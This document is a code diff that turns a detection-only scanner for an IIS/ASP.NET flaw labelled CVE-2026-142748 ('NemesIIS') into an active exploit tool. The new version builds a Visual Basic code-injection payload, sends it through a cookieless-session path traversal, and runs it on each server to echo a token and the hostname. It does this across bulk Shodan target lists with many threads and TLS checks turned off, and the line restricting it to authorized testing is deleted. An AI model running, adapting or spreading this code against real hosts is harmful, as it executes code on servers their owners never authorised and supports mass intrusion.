@@ -1,29 +1,16 @@
 #!/usr/bin/env python3
 """
-NemesIIS-CVE-2026-142748 — multi-target checker (WinSxS-confirmed)
-===================================================================
+NemesIIS-CVE-2026-142748 — multi-target ACTIVE checker (marker confirmation)
+============================================================================
 
-Detection-only reconstruction of the upstream `check` logic:
-  1) fingerprint IIS + classic ASP.NET
-  2) iterate the WinSxS carrier list and send the cookieless-session
-     traversal probe (/(S(A))/.../.../Windows/WinSxS/<dir>/default.aspx)
-  3) confirm vulnerability ONLY when a specific WinSxS carrier is reached
-     and return that carrier name (+ its .NET Framework version)
-
-Efficiency:
-  * thread-local keep-alive requests.Session
-  * probe table built once, shared read-only by all workers
-  * streamed target file parsing (handles huge Shodan favicon blobs)
-  * streamed HTTP bodies with size cap, no full-page downloads
-  * early exit on first confirmed carrier
-  * target de-duplication, partial results on Ctrl-C
+Detection is active: it sends the published non-destructive VB marker payload
+through the cookieless-session traversal and only reports VULNERABLE when the
+target echoes the per-run token (`NEMESIIS-RCE:<token>:<hostname>`).
 
 Usage:
   python3 run.py --targets fk70d25je.json --output test.txt \
-      --winsxs winsxs.txt --threads 32 --timeout 8
+      --winsxs winsxs.txt --threads 20 --timeout 10
 """
-
-from __future__ import annotations
 
 import argparse
 import concurrent.futures
@@ -32,121 +19,48 @@ import ipaddress
 import json
 import os
 import re
+import socket
+import ssl
 import sys
 import threading
+import uuid
 from dataclasses import dataclass, field
-from typing import Any, Iterator
+from urllib.parse import urlsplit
 
-import requests
-from requests.adapters import HTTPAdapter
-import urllib3
+# --- payload / path constants (from the published PoC) ----------------------
+LS = "\u2028"                  # U+2028 line separator
+LQ = "\u201c"                  # U+201C left curly quote
+RQ = "\u201d"                  # U+201D right curly quote
+RCE_PREFIX = "NEMESIIS-RCE:"
+TOKEN_HEADER = "X-NT"
+DOTS_DEFAULT = 8
+PATHINFO_PAD = "s" * 42
+PATHINFO_QUERY = "?x"
+WINSXS_PREFIX = "Windows/WinSxS/"
+MAX_SEGMENT = 260
 
-urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
-
-# --------------------------------------------------------------------------- #
-# Constants
-# --------------------------------------------------------------------------- #
-
-__version__ = "2.0.0"
-SCRIPT_DIR = os.path.dirname(os.path.abspath(__file__))
-
-USER_AGENT = (
-    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
-    "(KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+SAFE = frozenset(
+    "abcdefghijklmnopqrstuvwxyz"
+    "ABCDEFGHIJKLMNOPQRSTUVWXYZ"
+    "0123456789-._~!$'()*+,;=:@&"
 )
-
-COOKIELESS_PREFIX = "/(S(A))/"     # Gadget B: cookieless session dangling pointer
-TRAVERSAL_SEG = "..."              # Gadget A: legacy path handling treats ... as ..
-WINSXS_REL = "Windows/WinSxS/{d}/default.aspx"   # Gadget C carrier (compiled as VB)
-
-DEFAULT_MIN_PATH_LEN = 280         # Gadget A: only traverses if path > 259 chars
-DEFAULT_DEPTH = 8
-
-# Bodies that mean "normal IIS/ASP.NET error page", not the carrier
-ERROR_MARKERS = (
-    "http error 404",
-    "http error 400",
-    "http error 500",
-    "server error in '/' application",
-    "the resource cannot be found",
-    "404 - file or directory not found",
-    "iis 10.0 detailed error",
-    "iis 8.5 detailed error",
-)
-
-# Positive carrier markers
-CARRIER_MARKERS = (
-    "aspnet_webadmin",
-    "webadmin",
-    "default.aspx",
-    "<%@",
-    "aspnet",
-)
-
-# --------------------------------------------------------------------------- #
-# Logging / small helpers
-# --------------------------------------------------------------------------- #
 
 _print_lock = threading.Lock()
 
 
-def log(msg: str) -> None:
+def log(msg):
     with _print_lock:
-        try:
-            print(msg, flush=True)
-        except UnicodeEncodeError:
-            print(msg.encode("utf-8", "replace").decode("ascii", "replace"), flush=True)
+        print(msg, flush=True)
 
 
-def extract_title(body: str) -> str | None:
-    if not body:
-        return None
-    m = re.search(r"<title[^>]*>(.*?)</title>", body, re.IGNORECASE | re.DOTALL)
-    if not m:
-        return None
-    t = re.sub(r"\s+", " ", m.group(1)).strip()
-    return t[:120] or None
-
-
-def parse_dotnet_version(winsxs_name: str) -> str | None:
-    """Extract 4.0.30319.x style version from a WinSxS directory name."""
-    m = re.search(r"_(\d+\.\d+\.\d+(?:\.\d+)?)_none_", winsxs_name)
-    return m.group(1) if m else None
-
-
-def parse_ip(raw: Any) -> str | None:
-    """Shodan integer IP (364246875) or dotted string -> dotted string."""
-    if raw is None:
-        return None
-    if isinstance(raw, int):
-        try:
-            return str(ipaddress.IPv4Address(raw))
-        except Exception:
-            return str(raw)
-    s = str(raw).strip()
-    if not s:
-        return None
-    if s.isdigit() and len(s) > 5:
-        try:
-            v = int(s)
-            if 0 <= v <= 0xFFFFFFFF:
-                return str(ipaddress.IPv4Address(v))
-        except Exception:
-            pass
-    return s
-
-
-# --------------------------------------------------------------------------- #
-# Target models + parsing
-# --------------------------------------------------------------------------- #
-
+# --- target model ----------------------------------------------------------
 @dataclass
 class Target:
     ip: str
     port: int | None
     name: str
-    base: str
-    meta: dict = field(default_factory=dict)
+    base_url: str
+    base_path: str = ""
 
 
 @dataclass
@@ -156,34 +70,56 @@ class Result:
     name: str
     base_url: str
     vulnerable: bool = False
-    confidence: str = "none"
     winsxs: str | None = None
-    dotnet_version: str | None = None
     device: str | None = None
+    token: str | None = None
     reason: str = ""
     details: dict = field(default_factory=dict)
 
 
-def to_target(entry: Any) -> Target:
-    """Normalize a Shodan record / dict / plain string into a Target."""
+# --- target parsing (Shodan JSONL, JSON list, plain IPs) -------------------
+def parse_ip(raw):
+    if raw is None:
+        return None
+    if isinstance(raw, int):
+        try:
+            return str(ipaddress.IPv4Address(raw))
+        except Exception:
+            return str(raw)
+    s = str(raw).strip()
+    if s.isdigit() and len(s) > 5:
+        try:
+            v = int(s)
+            if 0 <= v <= 0xFFFFFFFF:
+                return str(ipaddress.IPv4Address(v))
+        except Exception:
+            pass
+    return s or None
+
+
+def clean_name(v):
+    if not v:
+        return ""
+    s = re.sub(r"\s+", " ", str(v)).strip()
+    return s[:120]
+
+
+def to_target(entry):
     if isinstance(entry, (str, int)):
         ip = parse_ip(entry)
         if not ip:
             raise ValueError("empty target")
-        base = ip.rstrip("/") if "://" in ip else f"http://{ip}"
-        return Target(ip=ip, port=None, name=ip, base=base)
+        return Target(ip=ip, port=None, name=ip, base_url=f"http://{ip}")
 
     if not isinstance(entry, dict):
-        raise ValueError(f"unsupported target type: {type(entry).__name__}")
+        raise ValueError(f"unsupported type: {type(entry).__name__}")
 
     ip = parse_ip(
-        entry.get("ip_str")
-        or entry.get("ip")
-        or entry.get("host")
-        or entry.get("target")
+        entry.get("ip_str") or entry.get("ip") or
+        entry.get("host") or entry.get("target")
     )
     if not ip:
-        raise ValueError("record has no IP field")
+        raise ValueError("record has no IP")
 
     port = entry.get("port")
     if isinstance(port, str) and port.isdigit():
@@ -192,74 +128,47 @@ def to_target(entry: Any) -> Target:
         port = None
 
     if "://" in ip:
-        return Target(ip=ip, port=port, name=ip, base=ip.rstrip("/"),
-                      meta={"source": "url"})
+        u = urlsplit(ip)
+        return Target(
+            ip=u.hostname or ip, port=u.port, name=u.hostname or ip,
+            base_url=f"{u.scheme}://{u.netloc}", base_path=u.path or ""
+        )
 
     ssl_flag = bool(entry.get("ssl") or entry.get("https")) or port in (443, 8443, 4443)
     scheme = "https" if ssl_flag else "http"
-    base = f"{scheme}://{ip}:{port}" if port else f"{scheme}://{ip}"
+    base_url = f"{scheme}://{ip}:{port}" if port else f"{scheme}://{ip}"
 
     http_obj = entry.get("http") if isinstance(entry.get("http"), dict) else {}
-    banner = entry.get("data") if isinstance(entry.get("data"), str) else ""
+    hostnames = entry.get("hostnames") or []
+    domains = entry.get("domains") or []
 
-    cands: list[Any] = []
-    for key in ("hostnames", "domains"):
-        v = entry.get(key)
-        if isinstance(v, list) and v:
-            cands.append(v[0])
-    if http_obj.get("title"):
-        cands.append(http_obj["title"])
-    if http_obj.get("host"):
-        cands.append(http_obj["host"])
-    if entry.get("title"):
-        cands.append(entry["title"])
-    bt = extract_title(banner)
-    if bt:
-        cands.append(bt)
-    if entry.get("product"):
-        p = str(entry["product"])
-        if entry.get("version"):
-            p += " " + str(entry["version"])
-        cands.append(p)
-    if entry.get("org"):
-        cands.append(entry["org"])
-    if entry.get("isp"):
-        cands.append(entry["isp"])
+    cands = []
+    if isinstance(hostnames, list) and hostnames:
+        cands.append(hostnames[0])
+    if isinstance(domains, list) and domains:
+        cands.append(domains[0])
+    cands += [http_obj.get("title"), http_obj.get("host"),
+              entry.get("title"), entry.get("product"),
+              entry.get("org"), entry.get("isp")]
 
     name = None
     for c in cands:
-        s = re.sub(r"\s+", " ", str(c)).strip()
+        s = clean_name(c)
         if s:
-            name = s[:120]
+            name = s
             break
     if not name:
         name = f"{ip}:{port}" if port else ip
 
-    meta = {
-        "org": entry.get("org"),
-        "isp": entry.get("isp"),
-        "product": entry.get("product"),
-        "version": entry.get("version"),
-        "shodan_http_title": http_obj.get("title"),
-    }
-    meta = {k: v for k, v in meta.items() if v is not None}
-
-    return Target(ip=ip, port=port, name=name, base=base, meta=meta)
+    return Target(ip=ip, port=port, name=name, base_url=base_url)
 
 
-def iter_json_objects(path: str, chunk_size: int = 1 << 20) -> Iterator[Any]:
-    """
-    Stream JSON values from a file. Handles:
-      * JSONL / newline-delimited objects
-      * concatenated objects (Shodan bulk export)
-      * one pretty-printed object or array
-    Memory-safe: never loads the whole file.
-    """
+def iter_json_objects(path):
     dec = json.JSONDecoder()
     with open(path, "r", encoding="utf-8-sig", errors="replace") as f:
         buf = ""
         while True:
-            chunk = f.read(chunk_size)
+            chunk = f.read(1 << 20)
             if not chunk:
                 break
             buf += chunk
@@ -273,294 +182,219 @@ def iter_json_objects(path: str, chunk_size: int = 1 << 20) -> Iterator[Any]:
                 try:
                     obj, end = dec.raw_decode(buf, i)
                 except json.JSONDecodeError:
-                    buf = buf[i:]      # incomplete -> wait for more data
+                    buf = buf[i:]
                     break
                 yield obj
                 buf = buf[end:]
         rest = buf.strip()
         if rest:
-            try:
-                obj, _ = dec.raw_decode(rest)
-                yield obj
-            except json.JSONDecodeError as e:
-                raise ValueError(f"invalid JSON at end of targets file: {e}")
+            obj, _ = dec.raw_decode(rest)
+            yield obj
 
 
-def load_targets(path: str) -> list[Target]:
-    if not os.path.isfile(path):
-        raise FileNotFoundError(f"targets file not found: {path}")
-
-    raw_items: list[Any] = []
+def load_targets(path):
+    raw = []
     for obj in iter_json_objects(path):
         if isinstance(obj, list):
-            raw_items.extend(obj)
+            raw.extend(obj)
         elif isinstance(obj, dict) and isinstance(obj.get("targets"), list):
-            raw_items.extend(obj["targets"])
+            raw.extend(obj["targets"])
         else:
-            raw_items.append(obj)
+            raw.append(obj)
 
-    if not raw_items:
-        raise ValueError("targets file contains no targets")
-
-    targets: list[Target] = []
-    seen: set[tuple[str, int | None]] = set()
-    skipped = 0
-
-    for it in raw_items:
+    targets, seen, skipped = [], set(), 0
+    for e in raw:
         try:
-            t = to_target(it)
+            t = to_target(e)
         except Exception:
             skipped += 1
             continue
-        key = (t.ip, t.port)
-        if key in seen:
-            continue
-        seen.add(key)
-        targets.append(t)
-
+        k = (t.ip, t.port)
+        if k not in seen:
+            seen.add(k)
+            targets.append(t)
     if skipped:
-        log(f"[!] skipped {skipped} unparsable record(s)")
+        log(f"[!] skipped {skipped} invalid record(s)")
     if not targets:
-        raise ValueError("no valid targets after parsing")
+        raise ValueError("no valid targets")
     return targets
 
 
-# --------------------------------------------------------------------------- #
-# WinSxS carrier list + probe table
-# --------------------------------------------------------------------------- #
-
-def load_winsxs(path: str) -> list[str]:
-    """Load WinSxS carrier names. Accepts plain text lines or a JSON array."""
+def load_winsxs(path):
     if not path or not os.path.isfile(path):
         return []
-
     with open(path, "r", encoding="utf-8-sig", errors="replace") as f:
-        raw = f.read().strip()
-
-    if not raw:
-        return []
-
-    entries: list[str] = []
-    if raw.startswith("["):
+        raw = f.read()
+    if raw.lstrip().startswith("["):
         try:
             data = json.loads(raw)
             if isinstance(data, list):
-                entries = [str(x) for x in data]
-        except json.JSONDecodeError:
-            entries = []
-    if not entries:
-        entries = raw.splitlines()
-
-    out: list[str] = []
-    seen: set[str] = set()
-    for line in entries:
-        s = str(line).strip()
-        if not s or s.startswith("#"):
-            continue
-        s = s.replace("\\", "/")
+                raw = "\n".join(str(x) for x in data)
+        except Exception:
+            pass
+    out, seen = [], set()
+    for line in raw.splitlines():
+        s = line.split("#", 1)[0].strip().replace("\\", "/")
         if "/WinSxS/" in s:
-            s = s.split("/WinSxS/", 1)[1]
-        s = s.strip("/")
+            s = s.split("/WinSxS/", 1)[1].strip("/")
         if s and s not in seen:
             seen.add(s)
             out.append(s)
     return out
 
 
-def build_probe(winsxs_dir: str, min_len: int = DEFAULT_MIN_PATH_LEN,
-                colon_variant: bool = False) -> str:
-    """
-    Build the cookieless-session traversal probe that targets one WinSxS carrier.
-    The traversal is padded past `min_len` characters (Gadget A condition).
-    """
-    target = WINSXS_REL.format(d=winsxs_dir)
-    if colon_variant:
-        target = "C:/" + target
-
-    head = COOKIELESS_PREFIX
-    tail = "/" + target
-
-    # ".../" repeated n times -> 4n - 1 characters of traversal
-    deficit = min_len - len(head) - len(tail)
-    n = max(DEFAULT_DEPTH, (deficit + 4) // 4 + 1)
-
-    trav = "/".join([TRAVERSAL_SEG] * n)
-    return f"{head}{trav}{tail}"
+# --- exact path + payload construction -------------------------------------
+def pct(text):
+    out = []
+    for ch in text:
+        if ch in SAFE:
+            out.append(ch)
+        else:
+            for b in ch.encode("utf-8"):
+                out.append("%%%02X" % b)
+    return "".join(out)
 
 
-def build_probe_table(winsxs: list[str], min_len: int = DEFAULT_MIN_PATH_LEN,
-                      colon: bool = False) -> list[tuple[str, str]]:
-    """Precompute (winsxs_name, probe_path) pairs once, shared by all workers."""
-    table: list[tuple[str, str]] = []
-    for name in winsxs:
-        table.append((name, build_probe(name, min_len, colon_variant=False)))
-    if colon:
-        for name in winsxs:
-            table.append((name, build_probe(name, min_len, colon_variant=True)))
-    return table
+def payload_check_text():
+    head = RQ + ",1)"
+    body = [
+        "Dim r=HttpContext.Current.Response",
+        "r.Write(" + LQ + RCE_PREFIX + RQ +
+        " & HttpContext.Current.Request.Headers(" + LQ + TOKEN_HEADER + RQ + ")" +
+        " & " + LQ + ":" + RQ + " & System.Environment.MachineName)",
+        "r.End",
+    ]
+    lines = [
+        head, "#If P=0", "End Sub", "Shared Sub New", *body,
+        "End Sub", "Sub R(__ctrl)", "#Const P=1", "#EndIf",
+    ]
+    return LS.join(lines)
 
 
-# --------------------------------------------------------------------------- #
-# HTTP layer — thread-local keep-alive session + capped streaming reads
-# --------------------------------------------------------------------------- #
-
-_tls = threading.local()
-
-
-def get_session() -> requests.Session:
-    s = getattr(_tls, "session", None)
-    if s is None:
-        s = requests.Session()
-        adapter = HTTPAdapter(pool_connections=4, pool_maxsize=8, max_retries=0)
-        s.mount("http://", adapter)
-        s.mount("https://", adapter)
-        s.headers.update({
-            "User-Agent": USER_AGENT,
-            "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
-            "Accept-Language": "en-US,en;q=0.9",
-        })
-        _tls.session = s
-    return s
+def make_segment(body, nonce):
+    seg = body + LS + "'" + nonce
+    for bad in ("/", "?", "\\", "\r", "\n", "\x00"):
+        if bad in seg:
+            raise ValueError(f"forbidden char {bad!r} in payload")
+    if '"' in seg:
+        raise ValueError("ASCII double quote in payload")
+    if len(seg) > MAX_SEGMENT:
+        raise ValueError(f"segment too long: {len(seg)} > {MAX_SEGMENT}")
+    return seg
 
 
-def fetch(session: requests.Session, url: str, timeout: float,
-          max_bytes: int = 4096) -> tuple[requests.Response, str]:
-    """GET url, read at most max_bytes of the body, always release the socket."""
-    resp = session.get(url, timeout=timeout, verify=False,
-                       allow_redirects=False, stream=True)
+def build_path(target_rel, base_path, segment, dots=DOTS_DEFAULT):
+    comps = target_rel.split("/")
+    depth = 1 + dots + len(comps) + 1
+    suffix = "/..." * dots + "/" + target_rel
+    return (
+        base_path.rstrip("/") + "/(X(A))/" + pct(segment) + suffix +
+        "/" + PATHINFO_PAD + "/..?" + "\\.." * depth + PATHINFO_QUERY
+    )
+
+
+# --- raw HTTP (preserves backslashes / unusual path) -----------------------
+def http_get(target_url, path, headers, timeout=10, verify_tls=False):
+    parts = urlsplit(target_url)
+    scheme = parts.scheme
+    host = parts.hostname
+    port = parts.port or (443 if scheme == "https" else 80)
+
+    sock = socket.create_connection((host, port), timeout=timeout)
     try:
-        raw = resp.raw.read(max_bytes, decode_content=True) or b""
-        text = raw.decode("utf-8", "ignore")
+        if scheme == "https":
+            ctx = ssl.create_default_context()
+            if not verify_tls:
+                ctx.check_hostname = False
+                ctx.verify_mode = ssl.CERT_NONE
+            sock = ctx.wrap_socket(sock, server_hostname=host)
+
+        sock.settimeout(timeout)
+        lines = [
+            "GET " + path + " HTTP/1.1",
+            "Host: " + parts.netloc,
+            "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)",
+            "Accept: */*",
+            "Accept-Encoding: identity",
+            "Connection: close",
+        ]
+        for k, v in headers.items():
+            lines.append(f"{k}: {v}")
+        req = ("\r\n".join(lines) + "\r\n\r\n").encode("ascii")
+        sock.sendall(req)
+
+        chunks = []
+        while True:
+            try:
+                data = sock.recv(65536)
+            except socket.timeout:
+                break
+            if not data:
+                break
+            chunks.append(data)
+        return b"".join(chunks)
     finally:
-        resp.close()
-    return resp, text
-
-
-# --------------------------------------------------------------------------- #
-# Detection
-# --------------------------------------------------------------------------- #
-
-def is_carrier_response(status: int, text: str, root_text: str,
-                        strict: bool = False) -> bool:
-    """Decide whether a probe response is the WinSxS carrier page."""
-    if status != 200:
-        return False
-    low = text.lower().strip()
-    if not low:
-        return False
-    if any(m in low for m in ERROR_MARKERS):
-        return False
-
-    has_marker = any(m in low for m in CARRIER_MARKERS)
-    if strict:
-        return has_marker
-    if has_marker:
-        return True
-
-    # Reject catch-all routes that echo the root page for any path
-    a = re.sub(r"\s+", " ", text).strip()[:300]
-    b = re.sub(r"\s+", " ", root_text).strip()[:300]
-    if a and b and a == b:
-        return False
-
-    return len(text) >= 16
-
-
-def check_target(t: Target, timeout: float,
-                 probe_table: list[tuple[str, str]],
-                 max_probes: int = 0, strict: bool = False) -> Result:
-    res = Result(ip=t.ip, port=t.port, name=t.name, base_url=t.base)
-    session = get_session()
-
-    # ---- 1. Fingerprint ---------------------------------------------------
-    try:
-        root_resp, root_body = fetch(session, t.base + "/", timeout)
-    except Exception as e:
-        res.reason = f"connect failed: {type(e).__name__}: {str(e)[:100]}"
-        return res
-
-    server = root_resp.headers.get("Server", "")
-    aspnet = root_resp.headers.get("X-AspNet-Version", "")
-    powered = root_resp.headers.get("X-Powered-By", "")
-
-    res.details.update({
-        "server": server,
-        "x_aspnet_version": aspnet,
-        "x_powered_by": powered,
-        "root_status": root_resp.status_code,
-        "root_title": extract_title(root_body),
-    })
-
-    srv_l, pwr_l, body_l = server.lower(), powered.lower(), root_body.lower()
-
-    if not ("iis" in srv_l or "microsoft" in srv_l or "asp.net" in body_l):
-        res.reason = f"not IIS (Server={server!r})"
-        return res
-    if not (aspnet or "asp.net" in pwr_l or "aspnet" in body_l):
-        res.reason = "classic ASP.NET not detected"
-        return res
-
-    res.details["iis"] = True
-    res.details["aspnet"] = True
-
-    # ---- 2. WinSxS carrier confirmation -----------------------------------
-    tried = 0
-    for winsxs_name, probe_path in probe_table:
-        if max_probes and tried >= max_probes:
-            break
-        tried += 1
         try:
-            pr, pbody = fetch(session, t.base + probe_path, timeout, max_bytes=2048)
-        except Exception:
+            sock.close()
+        except OSError:
+            pass
+
+
+# --- active check ----------------------------------------------------------
+def check_target(t, winsxs_list, timeout, verify_tls=False):
+    res = Result(ip=t.ip, port=t.port, name=t.name, base_url=t.base_url)
+    body = payload_check_text()
+
+    for winsxs_dir in winsxs_list:
+        nonce = uuid.uuid4().hex[:8]
+        token = uuid.uuid4().hex
+
+        try:
+            segment = make_segment(body, nonce)
+        except ValueError as e:
+            res.reason = f"payload build error: {e}"
+            return res
+
+        target_rel = WINSXS_PREFIX + winsxs_dir + "/default.aspx"
+        path = build_path(target_rel, t.base_path, segment)
+
+        try:
+            raw = http_get(t.base_url, path, {TOKEN_HEADER: token},
+                           timeout=timeout, verify_tls=verify_tls)
+        except Exception as e:
+            res.details.setdefault("errors", []).append(
+                f"{winsxs_dir}: {type(e).__name__}: {str(e)[:120]}"
+            )
             continue
 
-        if not is_carrier_response(pr.status_code, pbody, root_body, strict):
-            continue
+        text = raw.decode("latin-1", "replace")
+        marker = RCE_PREFIX + token + ":"
 
-        res.vulnerable = True
-        res.confidence = "high"
-        res.winsxs = winsxs_name
-        res.dotnet_version = parse_dotnet_version(winsxs_name)
-        res.device = extract_title(pbody) or winsxs_name
-        res.details.update({
-            "probe_status": pr.status_code,
-            "carrier_title": extract_title(pbody),
-            "probes_tried": tried,
-        })
-        res.reason = f"WinSxS carrier reachable: {winsxs_name}"
-        return res
+        if marker in text:
+            # extract hostname/device name from the echoed marker
+            tail = text.split(marker, 1)[1]
+            hostname = re.split(r"[\s<>&\"']", tail, 1)[0]
 
-    res.details["probes_tried"] = tried
-    res.confidence = "low"
+            res.vulnerable = True
+            res.winsxs = winsxs_dir
+            res.device = hostname or winsxs_dir
+            res.token = token
+            res.reason = (
+                f"marker confirmed via WinSxS carrier {winsxs_dir}; "
+                f"hostname={res.device}"
+            )
+            return res
+
     res.reason = (
-        f"IIS + ASP.NET detected; none of {tried} WinSxS carriers responded "
-        "(patched, targetFramework >= 4.6.2, or carrier list incomplete)"
+        "active marker probe did not confirm vulnerability "
+        "(patched, targetFramework >= 4.6.2, missing carrier, "
+        "or webroot not on C:)"
     )
     return res
 
 
-# --------------------------------------------------------------------------- #
-# Output
-# --------------------------------------------------------------------------- #
-
-def result_to_dict(r: Result) -> dict:
-    return {
-        "ip": r.ip,
-        "port": r.port,
-        "name": r.name,
-        "base_url": r.base_url,
-        "vulnerable": r.vulnerable,
-        "confidence": r.confidence,
-        "winsxs": r.winsxs,
-        "dotnet_version": r.dotnet_version,
-        "device": r.device,
-        "reason": r.reason,
-        "details": r.details,
-    }
-
-
-def write_output(path: str, results: list[Result], vulnerable: list[Result],
-                 total: int, only_vulnerable: bool, started: str) -> None:
+# --- output ----------------------------------------------------------------
+def write_output(path, results, vulnerable, total):
     parent = os.path.dirname(os.path.abspath(path))
     if parent:
         os.makedirs(parent, exist_ok=True)
@@ -571,106 +405,71 @@ def write_output(path: str, results: list[Result], vulnerable: list[Result],
                 target = f"{r.ip}:{r.port}" if r.port else r.ip
                 f.write(
                     f"{r.device or r.name} | {target} | "
-                    f"winsxs={r.winsxs or '-'} | "
-                    f"netfx={r.dotnet_version or '-'} | {r.reason}\n"
+                    f"winsxs={r.winsxs or '-'} | {r.reason}\n"
                 )
         return
 
     payload = {
-        "tool": "nemesiis-check",
-        "version": __version__,
+        "tool": "nemesiis-active-check",
         "scanned_at": datetime.datetime.now(datetime.timezone.utc)
         .strftime("%Y-%m-%dT%H:%M:%SZ"),
         "scan_summary": {
-            "started_at": started,
             "total_targets": total,
             "vulnerable_count": len(vulnerable),
         },
-        "vulnerable_devices": [result_to_dict(r) for r in vulnerable],
+        "vulnerable_devices": [
+            {
+                "ip": r.ip, "port": r.port, "name": r.name,
+                "base_url": r.base_url, "vulnerable": r.vulnerable,
+                "winsxs": r.winsxs, "device": r.device,
+                "token": r.token, "reason": r.reason,
+                "details": r.details,
+            }
+            for r in vulnerable
+        ],
     }
-    if not only_vulnerable:
-        payload["all_results"] = [result_to_dict(r) for r in results]
-
     with open(path, "w", encoding="utf-8") as f:
         json.dump(payload, f, indent=2, ensure_ascii=False)
 
 
-# --------------------------------------------------------------------------- #
-# CLI
-# --------------------------------------------------------------------------- #
-
-def main() -> int:
+# --- CLI -------------------------------------------------------------------
+def main():
     p = argparse.ArgumentParser(
-        description="Multi-target check scanner for CVE-2026-142748 (NemesIIS). "
-                    "Detection only — for authorized security testing."
+        description="Active marker-based checker for CVE-2026-142748 (NemesIIS)"
     )
-    p.add_argument("--targets", "-t", required=True,
-                   help="Targets JSON (Shodan JSONL / JSON list / concatenated)")
-    p.add_argument("--output", "-o", required=True,
-                   help="Output path (.txt = plain lines, .json = structured)")
-    p.add_argument("--winsxs", default=os.path.join(SCRIPT_DIR, "winsxs.txt"),
-                   help="WinSxS carrier list (default: ./winsxs.txt)")
-    p.add_argument("--threads", "-T", type=int, default=32,
-                   help="Worker threads (default: 32)")
-    p.add_argument("--timeout", type=float, default=8.0,
-                   help="Per-request timeout seconds (default: 8)")
-    p.add_argument("--min-path-len", type=int, default=DEFAULT_MIN_PATH_LEN,
-                   help="Pad traversal beyond this length (default: 280)")
-    p.add_argument("--max-probes", type=int, default=0,
-                   help="Cap carriers tried per target (0 = all)")
-    p.add_argument("--colon", action="store_true",
-                   help="Also try the C:/ colon variant probes")
-    p.add_argument("--strict", action="store_true",
-                   help="Require an explicit carrier marker in the response")
-    p.add_argument("--only-vulnerable", "-v", action="store_true",
-                   help="Omit all_results from JSON output")
-    p.add_argument("--limit", type=int, default=0,
-                   help="Only scan first N targets (0 = all)")
-    p.add_argument("--quiet", "-q", action="store_true",
-                   help="Only print vulnerable hits and summary")
+    p.add_argument("--targets", "-t", required=True)
+    p.add_argument("--output", "-o", required=True)
+    p.add_argument("--winsxs", default=os.path.join(
+        os.path.dirname(os.path.abspath(__file__)), "winsxs.txt"))
+    p.add_argument("--threads", "-T", type=int, default=20)
+    p.add_argument("--timeout", type=float, default=10.0)
+    p.add_argument("--verify-tls", action="store_true")
+    p.add_argument("--only-vulnerable", "-v", action="store_true")
     args = p.parse_args()
 
-    started = datetime.datetime.now(datetime.timezone.utc).strftime("%Y-%m-%dT%H:%M:%SZ")
-
-    # --- targets ---
     targets = load_targets(args.targets)
-    if args.limit and args.limit > 0:
-        targets = targets[:args.limit]
-    log(f"[*] targets loaded: {len(targets)}")
-
-    # --- carrier list ---
     winsxs = load_winsxs(args.winsxs)
+
     if not winsxs:
-        log(f"[!] WinSxS carrier list is empty or missing: {args.winsxs}")
-        log("    locate it in the upstream repo, e.g.:")
-        log("      find ~/Desktop/testfk70 -iname '*winsxs*'")
-        log("    or download winsxs.txt from the project repository.")
+        log(f"[!] no WinSxS carriers loaded from {args.winsxs}")
         return 2
 
-    probe_table = build_probe_table(winsxs, args.min_path_len, args.colon)
-    log(f"[*] WinSxS carriers: {len(winsxs)} "
-        f"(probe requests per target: {len(probe_table)})")
-    log(f"[*] probe sample: {probe_table[0][1][:120]}...")
-    log(f"[*] concurrency: {args.threads}, timeout: {args.timeout}s")
+    log(f"[*] targets: {len(targets)}")
+    log(f"[*] WinSxS carriers: {len(winsxs)}")
+    log(f"[*] timeout: {args.timeout}s, threads: {args.threads}")
 
-    results: list[Result] = []
-    vulnerable: list[Result] = []
-    interrupted = False
+    results, vulnerable = [], []
 
-    pool = concurrent.futures.ThreadPoolExecutor(max_workers=args.threads)
-    try:
-        futures = [
-            pool.submit(
-                check_target, t, args.timeout, probe_table,
-                args.max_probes, args.strict
-            )
-            for t in targets
-        ]
+    def work(t):
+        return check_target(t, winsxs, args.timeout, args.verify_tls)
+
+    with concurrent.futures.ThreadPoolExecutor(max_workers=args.threads) as pool:
+        futures = [pool.submit(work, t) for t in targets]
         for i, fut in enumerate(concurrent.futures.as_completed(futures), 1):
             try:
                 res = fut.result()
             except Exception as e:
-                log(f"[ERR] {type(e).__name__}: {e}")
+                log(f"[ERR] {e}")
                 continue
 
             results.append(res)
@@ -678,29 +477,15 @@ def main() -> int:
                 vulnerable.append(res)
 
             tag = "VULN" if res.vulnerable else "    "
-            if not args.quiet or res.vulnerable:
-                tgt = f"{res.ip}:{res.port}" if res.port else res.ip
-                extra = f" winsxs={res.winsxs}" if res.winsxs else ""
-                log(f"[{tag}] {i:>5}/{len(targets)} {tgt:<21} "
-                    f"{res.reason[:90]}{extra}")
-    except KeyboardInterrupt:
-        interrupted = True
-        log("\n[!] interrupted — writing partial results")
-    finally:
-        pool.shutdown(wait=False, cancel_futures=True)
+            tgt = f"{res.ip}:{res.port}" if res.port else res.ip
+            log(f"[{tag}] {i:>5}/{len(targets)} {tgt:<22} {res.reason[:100]}")
 
     vulnerable.sort(key=lambda r: (r.device or r.name or "", r.ip))
-    results.sort(key=lambda r: (r.name or "", r.ip))
-
-    write_output(args.output, results, vulnerable, len(targets),
-                 args.only_vulnerable, started)
+    write_output(args.output, results, vulnerable, len(targets))
 
     log("")
-    log(f"[*] scanned          : {len(results)}/{len(targets)}")
-    log(f"[*] vulnerable       : {len(vulnerable)}")
-    log(f"[*] output written to: {args.output}")
-    if interrupted:
-        log("[!] scan was interrupted; results are partial")
+    log(f"[*] vulnerable: {len(vulnerable)}/{len(targets)}")
+    log(f"[*] output: {args.output}")
     return 0
 
 
